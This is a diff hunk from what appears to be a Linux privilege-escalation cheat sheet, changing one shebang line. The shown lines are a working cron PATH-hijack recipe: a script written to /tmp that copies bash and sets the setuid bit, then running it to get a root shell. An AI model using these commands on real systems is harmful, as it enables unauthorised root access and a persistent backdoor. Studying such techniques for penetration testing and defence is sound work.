@@ -154,7 +154,7 @@ cat /etc/exports
 ```bash
 # If cron job uses relative paths:
 # Create malicious binary in writable PATH directory
-echo '#!/usr/bin/env bash\ncp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /tmp/command_name
+echo '#!/bin/bash\ncp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /tmp/command_name
 chmod +x /tmp/command_name
 # Wait for cron to execute, then:
 /tmp/rootbash -p
